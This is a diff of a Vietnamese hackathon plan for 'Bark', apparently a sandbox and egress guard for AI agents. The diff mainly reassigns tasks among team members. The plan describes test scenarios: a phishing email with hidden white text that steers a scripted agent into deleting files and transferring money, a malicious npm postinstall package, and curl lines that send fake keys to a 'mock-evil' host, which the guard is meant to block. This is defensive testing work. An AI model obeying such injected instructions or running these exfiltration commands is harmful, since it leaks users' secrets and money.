@@ -31,22 +31,27 @@ Tài liệu này chia Bark thành các task nhỏ, sao cho **4 người, mỗi n
 
 ### 2.2. Làn chạy của từng người
 
+Đội có **2 người dùng model mạnh (A, B)** làm phần nền và đường găng, **2 người dùng model thường (C, D)** làm phần đặc tả đủ, file tách riêng. Lý do và luật đi kèm: [bark-quy-tac.md](bark-quy-tac.md) mục 12.
+
 Mỗi người có tối đa **2 làn**, mỗi làn là một agent trong một worktree riêng. Trong một làn, task chạy lần lượt. Hai làn chạy cùng lúc.
 
 ```
-Giờ      0    1         3         5         7         9   10        12        14
-         │    │         │         │         │         │    │         │         │
-A  làn 1 [T00]─[T12 luật lừa đảo ]──[T13 dữ liệu + reset]───[I1]──[T15 s1ngularity]─[T17 đo]
-   làn 2      [T10 bank][T11 mail+evil]  (review, merge PR theo lô)    [T16 github-lite]
-B  làn 1      [T20 lõi Egress    ][T23 outbox + policy][T24 khóa giả][I1]─[T25 TLS + T26 GitHub]
-   làn 2      [T21 agent cô Lan][T22 image Egress]
-C  làn 1      [T30 API runs, effects][T32 API Egress + SSE][T33 nối màn hình][I1]─[T34 thử người dùng]
-   làn 2      [T31 màn hình duyệt (dữ liệu mẫu)][T24b gửi lại khi duyệt]
-D  làn 1 [T01]─[T40 docker run + CLI][T44 bark run đầy đủ][T45 sandbox service][I1]─[T46 image dev][T47 pause + vùng cấm]
-   làn 2      [T41 image office + entry.sh][T42 volume bản sao][T43 tự kiểm]
+Giờ        0    1         3         5         7         9   10        12        14
+           │    │         │         │         │         │    │         │         │
+A  làn 1  [T01]─[T40 docker run + CLI][T42 volume bản sao][T44 bark run][I1]─[T46 image dev][T47 pause + vùng cấm]
+(mạnh,    làn 2 [T41 image office][T43 tự kiểm][T22 image Egress][T45 sandbox]  + review, merge PR theo lô
+ Lead)
+B  làn 1  [T00]─[T20 lõi Egress    ][T23 outbox + policy][T24 khóa giả][I1]─[T25 TLS][T26 GitHub]
+(mạnh)    làn 2 [T30 API runs, effects][T32 API Egress + SSE][T24b gửi lại]
+C  làn 1  [T31 màn hình duyệt (dữ liệu mẫu)][T33 nối API thật + SSE]  [I1]─[T34 thử người dùng]
+(thường)  làn 2 [T51 khung slide, lời thoại ...........................][T50 video 1]
+D  làn 1  [T10 bank][T11 mail+evil][T13 dữ liệu + reset]  [T16 github-lite][I1]─[T15 s1ngularity]
+(thường)  làn 2 [T12 luật lừa đảo][T21 agent cô Lan]                    [I1]─[T52 README][T17 đo]
 ```
 
-**Đường găng** (chuỗi dài nhất, quyết định CP2): T00 → T20 → T23 → T24 → I1, khoảng 6,5 giờ lạc quan, nằm trong khung giờ 1–10. Người làn này (B, làn 1) không nhận thêm việc nào khác.
+**Đường găng** (chuỗi dài nhất, quyết định CP2): T00 → T20 → T23 → T24 → I1, khoảng 9,5 giờ trừ hao, gần như không còn đệm. Người làn này (B, làn 1) không nhận thêm việc nào khác; Lead merge PR của làn này ngay khi sẵn sàng.
+
+**Giờ P0 sau trừ hao:** A khoảng 16 giờ trên 2 làn (cộng merge), B khoảng 17,5 giờ trên 2 làn, C khoảng 6 giờ code cộng 7 giờ slide, video, D khoảng 11 giờ. C, D ít giờ code hơn vì việc dễ hơn; phần dư dùng cho P1a làm sớm (T16) và pitch.
 
 ## 3. Hợp đồng (T00 chép nguyên phần này)
 
@@ -101,7 +106,7 @@ type Run = {
 type Provenance = { id: string; runId: string; kind: 'mail' | 'web' | 'file';
                     from?: string; title?: string; contentRef: string; at: string };
 
-// Luật lừa đảo (A viết, C gọi)
+// Luật lừa đảo (D viết, B gọi)
 function analyze(effect: Effect, ctx: {
   sources: Provenance[];                 // nội dung lạ agent đã đọc trong phiên
   contacts: { name: string; email: string; role?: string }[];
@@ -109,7 +114,7 @@ function analyze(effect: Effect, ctx: {
   thresholdVnd: number;                  // mặc định 10_000_000
 }): Reason[];
 
-// Điều khiển sandbox (D viết, C gọi)
+// Điều khiển sandbox (A viết, B gọi)
 interface SandboxControl {
   pause(runId: string): Promise<void>;
   resume(runId: string): Promise<void>;
@@ -159,8 +164,8 @@ web/         (starter) giao diện
 egress/      package.json, src/                       B
 mocks/       package.json, src/, data/                A
 cli/         package.json, src/                       D
-images/      agent-office/, agent-dev/, egress/       D, B
-scenarios/   co-lan/, s1ngularity/, measure.ts         A, B
+images/      agent-office/, agent-dev/, egress/       A
+scenarios/   co-lan/, s1ngularity/, measure.ts         D
 scripts/     demo-reset.ts                            A
 policy.json                                           B
 ```
@@ -189,7 +194,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 
 ### Đợt 0 (giờ 0–1)
 
-**T00 · Hợp đồng và khung repo** · A · P0 · 1 / 1 giờ
+**T00 · Hợp đồng và khung repo** · B · P0 · 1 / 1 giờ
 - **Làm:**
   - Chép mục 3 vào `docs/API.md` và `shared/src/contract.ts`.
   - Tạo khung repo ở 3.5, thêm workspace và script vào `package.json` gốc.
@@ -198,7 +203,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **File:** `docs/API.md`, `shared/**`, `package.json` gốc, `server/src/schema/001-bark.sql`, `.gitignore`, `.env.example`, `package.json` của từng workspace mới.
 - **Xong khi:** `npm install && npm run check` pass; cả đội đã đọc hợp đồng.
 
-**T01 · Phép thử số 0 trên máy demo** · D · P0 · 1 / 1 giờ
+**T01 · Phép thử số 0 trên máy demo** · A · P0 · 1 / 1 giờ
 - **Làm:** chạy các phép thử ở kiến trúc mục 15, ghi kết quả.
 - **File:** `docs/phep-thu-0.md`.
 - **Xong khi:** biết chắc 4 điều:
@@ -211,20 +216,20 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 
 ### Đợt 1 (giờ 1–5)
 
-**T10 · mock-bank** · A · P0 · 1 / 1,5 giờ
+**T10 · mock-bank** · D · P0 · 1 / 1,5 giờ
 - **File:** `mocks/src/bank.ts`, `mocks/data/bank.json`.
 - **Xong khi:**
   - các endpoint ở 3.4 chạy;
   - chuyển hai lần cùng `Idempotency-Key` chỉ trừ tiền một lần;
   - trang `GET /` hiện số dư to, để chiếu lên màn hình.
 
-**T11 · mock-mail + mock-evil** · A · P0 · 1 / 1,5 giờ
+**T11 · mock-mail + mock-evil** · D · P0 · 1 / 1,5 giờ
 - **File:** `mocks/src/mail.ts`, `mocks/src/evil.ts`, `mocks/data/mail.json`.
 - **Xong khi:**
   - hộp thư trả email lừa đảo (kiến trúc 11.3), có đoạn chữ trắng trong `html`;
   - `mock-evil` có trang `GET /` liệt kê request đã nhận.
 
-**T12 · Luật lừa đảo** · A · P0 · 2 / 3 giờ
+**T12 · Luật lừa đảo** · D · P0 · 2 / 3 giờ
 - **Làm:** hàm `analyze()` đúng chữ ký ở 3.2, với 6 luật: `nguon-ngoai`, `gia-danh`, `doi-gap`, `giu-bi-mat`, `tai-khoan-la`, `so-tien-lon`. Lời giải thích viết bằng lời đời thường.
 - **File:** `server/src/services/analyze/*.ts`, `server/src/services/analyze/fixtures/*.json`.
 - **Giả bằng:** fixture JSON (email lừa đảo, một email hợp lệ, danh bạ, lịch sử chuyển khoản), không cần server chạy.
@@ -246,7 +251,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
   - `curl -x … http://evil.example` bị chặn;
   - log ghi từng request.
 
-**T21 · Agent kịch bản cô Lan** · B · P0 · 1 / 1,5 giờ
+**T21 · Agent kịch bản cô Lan** · D · P0 · 1 / 1,5 giờ
 - **Làm:** script Node đóng vai agent đã bị lừa. Lần lượt:
   1. đọc hộp thư;
   2. xóa `HopDong`;
@@ -259,7 +264,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **Giả bằng:** chạy thẳng tới mock (không qua proxy) để thử logic.
 - **Xong khi:** chạy không lỗi với `HTTP_PROXY` và khi không có `HTTP_PROXY`.
 
-**T22 · Image và container Egress** · B · P0 · 1 / 1,5 giờ
+**T22 · Image và container Egress** · A · P0 · 1 / 1,5 giờ
 - **Làm:**
   - Dockerfile cho Egress;
   - lệnh `npm run egress` chạy container với volume socket;
@@ -269,7 +274,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **Giả bằng:** stub `secrets` từ file `.bark/secrets.json` nếu Control chưa có route.
 - **Xong khi:** từ một container `alpine` không mạng, gắn volume socket, `curl --unix-socket` tới được `mock-bank`.
 
-**T30 · API Control: runs, effects, sổ cái** · C · P0 · 2 / 3 giờ
+**T30 · API Control: runs, effects, sổ cái** · B · P0 · 2 / 3 giờ
 - **Làm:**
   - route `runs` và `effects` ở 3.3 (phần token `ui` và `cli`);
   - sổ cái chỉ ghi thêm, có chuỗi băm (`prevHash`, `hash`);
@@ -291,7 +296,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **Giả bằng:** JSON mẫu theo kiểu `Effect` ngay trong `features/review/sample.ts`.
 - **Xong khi:** đủ 4 trạng thái (loading, error, empty, data); đẹp ở 1440px và 375px.
 
-**T40 · Lệnh `docker run` và khung CLI** · D · P0 · 2 / 3 giờ
+**T40 · Lệnh `docker run` và khung CLI** · A · P0 · 2 / 3 giờ
 - **Làm:**
   - `docker.ts` dựng lệnh **cố định** (kiến trúc 2.2), không cho truyền thêm cờ;
   - CLI `bark run --profile --workspace -- <lệnh>`.
@@ -301,12 +306,12 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
   - `npm run bark -- run --profile office -- sh` mở shell trong container;
   - `ip -o link` chỉ có `lo`.
 
-**T41 · Image `agent-office` + `entry.sh`** · D · P0 · 1,5 / 2 giờ
+**T41 · Image `agent-office` + `entry.sh`** · A · P0 · 1,5 / 2 giờ
 - **Làm:** Dockerfile và `entry.sh` theo kiến trúc mục 5–6: socat `127.0.0.1:3128` → socket, chạy tự kiểm (để trống cho T43), rồi `exec` lệnh.
 - **File:** `images/agent-office/**`.
 - **Xong khi:** trong container, `curl -x 127.0.0.1:3128 http://mock-bank/balance` đi tới socket.
 
-**T42 · Volume bản sao và quay lại** · D · P0 · 2 / 3 giờ
+**T42 · Volume bản sao và quay lại** · A · P0 · 2 / 3 giờ
 - **Làm:**
   - chép thư mục vào volume bằng `tar` (bỏ `node_modules`, `.venv`, `dist`);
   - ghi bảng băm gốc;
@@ -318,7 +323,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 
 ### Đợt 2 (giờ 5–9)
 
-**T13 · Dữ liệu trông thật + `demo:reset`** · A · P0 · 1,5 / 2 giờ
+**T13 · Dữ liệu trông thật + `demo:reset`** · D · P0 · 1,5 / 2 giờ
 - **Làm:**
   - 7 email buổi sáng;
   - 20 giao dịch với 6 người nhận quen, số dư 120 triệu;
@@ -346,7 +351,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **Cần:** T23.
 - **Xong khi:** `curl -x … http://mock-evil/collect -d "k=bark_fake_BANK_…"` bị chặn, `mock-evil` không nhận gì, có effect 🔴.
 
-**T24b · Gửi lại khi được duyệt** · C (làn 2) · P0 · 1,5 / 2 giờ
+**T24b · Gửi lại khi được duyệt** · B · P0 · 1,5 / 2 giờ
 - **Làm:**
   - Egress hỏi `GET /api/egress/approved` mỗi giây;
   - gửi lại **đúng** request đã lưu, thay khóa thật, kèm `Idempotency-Key: <effectId>`;
@@ -357,7 +362,7 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **Giả bằng:** effect mẫu trong file.
 - **Xong khi:** duyệt thì ngân hàng trừ tiền đúng một lần, kể cả khi bấm Cho phép hai lần.
 
-**T32 · API cho Egress + SSE** · C · P0 · 2 / 3 giờ
+**T32 · API cho Egress + SSE** · B · P0 · 2 / 3 giờ
 - **Làm:**
   - các route `/api/egress/*` ở 3.3;
   - khi nhận effect `irreversible` thì gọi `analyze()` của T12 để điền `reasons`;
@@ -380,13 +385,13 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **Cần:** T31, T32.
 - **Xong khi:** chạy `curl` gửi effect giả, màn hình cập nhật không cần tải lại.
 
-**T43 · Tự kiểm trong container** · D · P0 · 1,5 / 2 giờ
+**T43 · Tự kiểm trong container** · A · P0 · 1,5 / 2 giờ
 - **Làm:** 7 phép thử P0 (kiến trúc mục 9: 1, 2, 3, 4, 5, 8, 9). Lọt một phép thì không chạy agent, thoát với mã lỗi.
 - **File:** `images/agent-office/selftest/**`.
 - **Cần:** T41.
 - **Xong khi:** cố ý chạy container có mạng thì tự kiểm báo lỗi và dừng.
 
-**T44 · `bark run` đầy đủ** · D · P0 · 1,5 / 2 giờ
+**T44 · `bark run` đầy đủ** · A · P0 · 1,5 / 2 giờ
 - **Làm:**
   - đăng ký phiên với Control (`POST /api/runs`);
   - chép bản sao (T42);
@@ -397,14 +402,14 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 - **Cần:** T40, T42.
 - **Xong khi:** một lệnh chạy được kịch bản cô Lan; terminal in đúng kiến trúc 12.1.
 
-**T45 · Điều khiển sandbox từ Control** · D · P0 · 1 / 1,5 giờ
+**T45 · Điều khiển sandbox từ Control** · A · P0 · 1 / 1,5 giờ
 - **Làm:** cài `SandboxControl` (3.2) bằng `docker pause`, `docker unpause`, `docker rm -f` và xóa volume.
 - **File:** `server/src/services/sandbox.ts`.
 - **Xong khi:** `POST /api/runs/:id/rollback` xóa volume; `pause` đóng băng container.
 
 ### Ráp (giờ 9–10)
 
-**I1 · Ráp kịch bản cô Lan** · cả đội, D lái máy · P0
+**I1 · Ráp kịch bản cô Lan** · cả đội, A lái máy · P0
 - **Làm:** `demo:reset` → `bark run` → duyệt → Quay lại. Sửa lỗi tích hợp tại chỗ; mỗi lỗi là một PR `fix/` nhỏ, Lead merge ngay.
 - **Xong khi:** đạt CP2 (kế hoạch mục 7).
 
@@ -414,21 +419,21 @@ Script trỏ tới file chưa tồn tại thì báo lỗi rõ ràng cho tới kh
 |---|---|---|---|---|---|
 | **T25** Giải mã TLS, CA theo phiên | B | 2 / 3 | `egress/src/tls.ts`, phần CA trong `cli/src/run.ts` (chỉ thêm) | I1 | `curl https://api.github.com/...` trong container đi qua Egress, Egress đọc được đường dẫn |
 | **T26** Luật GitHub: tạo repo vào outbox | B | 1 / 1,5 | `egress/src/protocols/github.ts`, `policy.json` (thêm dòng) | T25 | `POST /user/repos` thành 🟡 "Tạo repo CÔNG KHAI" |
-| **T16** github-lite mock | A | 1 / 1,5 | `mocks/src/github-lite.ts` | — | Trả câu trả lời giống GitHub cho 2 endpoint |
-| **T15** Kịch bản s1ngularity thu nhỏ | A | 2 / 3 | `scenarios/s1ngularity/**` (gói npm độc có `postinstall`) | T26, T46 | Đạt CP3 |
-| **T17** Script đo 3 cấu hình | A | 1,5 / 2 | `scenarios/measure.ts` | I1 | In bảng: tác hại, việc hợp lệ hoàn thành, số lần phải hỏi |
-| **T46** Image `agent-dev` | D | 1,5 / 2 | `images/agent-dev/**` | I1 | Claude Code, git, npm chạy trong container không mạng, qua proxy |
-| **T47** Tạm dừng khi 🔴 + vùng cấm chỉ đọc + phép thử 7b | D | 2 / 3 | `cli/src/guard.ts`, `images/agent-dev/selftest/7b.sh` | T46 | `mv .git/hooks .git/h2` thất bại; effect 🔴 làm container đứng |
+| **T16** github-lite mock | D | 1 / 1,5 | `mocks/src/github-lite.ts` | — | Trả câu trả lời giống GitHub cho 2 endpoint |
+| **T15** Kịch bản s1ngularity thu nhỏ | D | 2 / 3 | `scenarios/s1ngularity/**` (gói npm độc có `postinstall`) | T26, T46 | Đạt CP3 |
+| **T17** Script đo 3 cấu hình | D | 1,5 / 2 | `scenarios/measure.ts` | I1 | In bảng: tác hại, việc hợp lệ hoàn thành, số lần phải hỏi |
+| **T46** Image `agent-dev` | A | 1,5 / 2 | `images/agent-dev/**` | I1 | Claude Code, git, npm chạy trong container không mạng, qua proxy |
+| **T47** Tạm dừng khi 🔴 + vùng cấm chỉ đọc + phép thử 7b | A | 2 / 3 | `cli/src/guard.ts`, `images/agent-dev/selftest/7b.sh` | T46 | `mv .git/hooks .git/h2` thất bại; effect 🔴 làm container đứng |
 | **T34** Thử với 3–5 người, sửa lời | C | 2 / 3 | `web/src/features/review/**` | I1 | Ghi lại góp ý; người thử hiểu vì sao lệnh chuyển tiền đáng ngờ mà không cần giải thích |
 
 ### Đợt 4 (giờ 14–15, P1b, chỉ khi dư giờ)
 
 | Task | Người | File |
 |---|---|---|
-| **T48** Áp thay đổi + diff + gắn cờ mã độc | D, A | `cli/src/apply.ts`, `server/src/services/diffflags.ts` |
+| **T48** Áp thay đổi + diff + gắn cờ mã độc | A | `cli/src/apply.ts`, `server/src/services/diffflags.ts` |
 | **T27** `git push` vào outbox | B | `egress/src/protocols/git.ts` |
 | **T28** Chặn `npm publish`, siết theo nhiễm, dò rò rỉ | B | `egress/src/protocols/npm.ts`, `egress/src/dlp.ts` |
-| **T49** Seccomp riêng | D | `images/seccomp/bark-agent.json` |
+| **T49** Seccomp riêng | A | `images/seccomp/bark-agent.json` |
 | **T29** Cổng MCP ghim hash | B | `egress/src/mcp/**` |
 | **T35** Đèn trạng thái | C | `web/src/features/status/**` |
 
@@ -481,7 +486,7 @@ claude    # rồi: /work-issue 20
 
 **Hai thứ dùng chung trên một máy, phải chia:**
 - **Tên volume và container Docker:** mỗi worktree đặt `BARK_PREFIX=wtT20` để volume thành `wtT20-r42-work`, không đụng của người khác.
-- **Cổng mock 4001–4004:** chỉ một bản mock chạy chung cho cả máy (làn của A). Các worktree khác dùng chung, không tự chạy mock riêng.
+- **Cổng mock 4001–4004:** chỉ một bản mock chạy chung cho cả máy (làn D1). Các worktree khác dùng chung, không tự chạy mock riêng.
 
 **Nhịp merge:**
 - Lead merge theo lô mỗi giờ, ưu tiên task trên đường găng.
